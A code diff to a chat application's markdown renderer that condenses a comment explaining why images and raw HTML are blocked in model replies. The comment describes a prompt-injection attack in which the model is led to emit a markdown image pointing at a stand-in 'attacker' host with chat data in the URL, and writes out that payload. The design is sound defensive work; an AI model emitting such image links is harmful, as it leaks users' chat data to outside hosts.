@@ -16,20 +16,10 @@ import {
 } from "./inline-citation";
 
 /*
- * The chat's markdown renderer (Streamdown + Shiki). It is the heaviest
- * part of the chat, so it is only ever loaded lazily (`LazyMarkdown` in
- * message.tsx) — import it nowhere else.
- *
- * Model output is untrusted: a prompt injection can ask the model to embed
- * `![](https://attacker/?d=<chat data>)`, which the browser would fetch on
- * render. So a reply never loads an image:
- * - no raw HTML (Streamdown's `raw` plugin is left out — `<img>`,
- *   `<picture>` and friends stay text);
- * - the sanitizer stays on and `harden` blocks every image
- *   ("[Image blocked: alt]"); links still work, Streamdown asks before
- *   opening an external one;
- * - as a second layer the `img` component never renders an `<img>`, only
- *   the URL as text.
+ * Streamdown + Shiki; heavy, so only loaded lazily via `LazyMarkdown`.
+ * Model output is untrusted: an injected `![](https://attacker/?d=…)` would
+ * leak chat data on render. So no raw HTML, `harden` blocks every image, and
+ * the `img` component renders only the URL as text.
  */
 
 type Pluggable = NonNullable<
@@ -68,7 +58,6 @@ const DefaultLink = defaultComponents.a as (
 	props: ComponentProps<"a">,
 ) => ReactNode;
 
-/** `[n]` citation links become inline citations; other links stay Streamdown's. */
 function citationComponents(citations: InlineCitationSource[]) {
 	return {
 		...components,
